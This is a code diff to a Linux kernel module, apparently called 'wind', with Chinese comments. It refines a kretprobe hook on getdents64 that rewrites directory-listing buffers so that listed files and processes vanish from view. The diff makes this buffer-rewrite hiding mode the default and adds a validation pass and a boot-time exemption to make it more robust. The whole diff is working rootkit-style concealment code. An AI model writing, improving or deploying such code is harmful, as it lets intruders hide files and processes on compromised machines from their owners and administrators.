@@ -60,7 +60,7 @@ MODULE_PARM_DESC(hide_enable, "1=启用文件/进程隐藏(默认), 0=只登记�
  *       完全不碰内核 dir_context; 需要手动打开:
  *       insmod wind.ko hide_mode=2)
  */
-static int hide_mode = 1;
+static int hide_mode = 2;
 module_param_named(hide_mode, hide_mode, int, 0644);
 MODULE_PARM_DESC(hide_mode, "0=off 1=filldir 探针(默认) 2=getdents64 缓冲重写");
 #define HIDE_MAX_PROBES 3
@@ -217,44 +217,90 @@ static int hide_gd_entry(struct kretprobe_instance *ri, struct pt_regs *regs)
 	return 0;
 }
 
+/* 第一遍只读校验: 整段必须是完整的 linux_dirent64 序列。
+ * 有任何一项不合法就整段放弃, 绝不改动返回值和缓冲 —— 避免半途截断
+ * 导致目录列表缺项。返回命中隐藏名单的条数, valid 表示序列完整。 */
+static int hide_gd_validate(void __user *buf, long n, bool *valid)
+{
+	unsigned long pos = 0;
+	int hidden = 0;
+
+	*valid = false;
+	while (pos + 19 <= (unsigned long)n) {
+		u8 hdr[19];
+		u16 reclen;
+		int namlen;
+		char name[NAME_MAX + 1];
+
+		if (wind_copy_from_user_nofault(hdr,
+				(const u8 __user *)buf + pos, sizeof(hdr)))
+			return 0;
+		reclen = *(u16 *)(hdr + 16);
+		if (reclen < 20 || (reclen & 7) ||
+		    pos + reclen > (unsigned long)n)
+			return 0;
+		namlen = (int)reclen - 19;
+		if (namlen <= 0 || namlen > NAME_MAX)
+			return 0;
+		if (wind_copy_from_user_nofault(name,
+				(const u8 __user *)buf + pos + 19, namlen))
+			return 0;
+		if (name[namlen - 1] != '\0')
+			return 0;
+		if (name_is_hidden(name, namlen - 1))
+			hidden++;
+		pos += reclen;
+	}
+	if (pos != (unsigned long)n)
+		return 0;
+	*valid = true;
+	return hidden;
+}
+
 static int hide_gd_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
 {
 	struct hide_gd_args *a = (void *)ri->data;
 	long n = (long)regs_return_value(regs);
 	unsigned long rpos = 0, wpos = 0;
-	u8 hdr[19];
-	char name[NAME_MAX + 1];
+	bool valid = false;
+	int hidden;
 
 	if (n <= 0 || !a->buf)
 		return 0;
 	if (!READ_ONCE(hidden_file_count) && !READ_ONCE(hidden_pid_count))
 		return 0;
+	/* 开机早期(init)的目录枚举一律不碰: 即使过滤逻辑有 bug 也伤不到开机 */
+	if (current->tgid <= 1)
+		return 0;
 
-	while (rpos + sizeof(hdr) <= (unsigned long)n) {
+	g_wind_hide_calls++;
+	hidden = hide_gd_validate(a->buf, n, &valid);
+	if (!valid || hidden == 0)
+		return 0;
+
+	/* 第二遍: 把未隐藏的项前移, 跳过命中的项 */
+	while (rpos + 19 <= (unsigned long)n) {
+		u8 hdr[19];
 		u16 reclen;
 		int namlen;
+		char name[NAME_MAX + 1];
 
 		if (wind_copy_from_user_nofault(hdr,
 				(const u8 __user *)a->buf + rpos, sizeof(hdr)))
-			break;
+			return 0;
 		reclen = *(u16 *)(hdr + 16);
-		/* d_reclen 必须 >= 20、8 字节对齐、且不越过本次返回长度 */
-		if (reclen < 20 || (reclen & 7) ||
-		    rpos + reclen > (unsigned long)n)
-			break;
 		namlen = (int)reclen - 19;
-		if (namlen <= 0 || namlen > NAME_MAX)
-			break;
 		if (wind_copy_from_user_nofault(name,
 				(const u8 __user *)a->buf + rpos + 19, namlen))
-			break;
-		name[namlen - 1] = '\0';	/* 尾部 NUL 在 reclen 内 */
+			return 0;
 		if (name_is_hidden(name, namlen - 1)) {
 			g_wind_hide_hits++;
 			rpos += reclen;
 			continue;
 		}
 		if (wpos != rpos) {
+			/* 写失败就停在这一项, 已前移的部分是完整前缀, 返回值按
+			 * wpos 修正即可, 不会出现半截条目 */
 			if (wind_copy_to_user_nofault((u8 __user *)a->buf + wpos,
 					hdr, sizeof(hdr)) ||
 			    wind_copy_to_user_nofault((u8 __user *)a->buf + wpos + 19,
@@ -264,8 +310,7 @@ static int hide_gd_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
 		wpos += reclen;
 		rpos += reclen;
 	}
-	if (wpos != rpos)
-		regs_set_return_value(regs, wpos);
+	regs_set_return_value(regs, wpos);
 	return 0;
 }
 
